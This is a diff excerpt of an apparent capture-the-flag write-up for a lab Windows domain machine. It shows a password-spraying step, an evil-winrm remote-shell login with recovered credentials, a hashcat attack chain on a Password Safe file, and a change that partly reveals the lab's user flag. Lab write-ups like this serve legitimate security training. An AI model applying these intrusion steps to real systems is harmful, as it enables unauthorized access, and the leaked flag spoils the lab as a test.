@@ -1360,7 +1360,7 @@ ethan holds DCSync privileges over the domain.</code></pre>
 <p>Spraying the recovered passwords across enabled domain users confirms valid credentials for emily. Connecting over WinRM (5985) with evil-winrm gives shell access and user.txt:</p>
 <pre class="term"><code><span class="p">$</span> evil-winrm -i 10.10.11.42 -u "emily" -p "################"
 <span class="p">$</span> type C:\Users\emily\Desktop\user.txt
-<span class="c"># Flag: ################</span></code></pre>
+<span class="c"># Flag: 840854d99bef0a3fe4cd14cf--------</span></code></pre>
 <pre class="term"><code>benjamin --(FTP :21)--&gt; Backup.psafe3 --(hashcat -m 5200)--&gt; Vault Creds
                                                                   |
                                                    (Password Spray) v
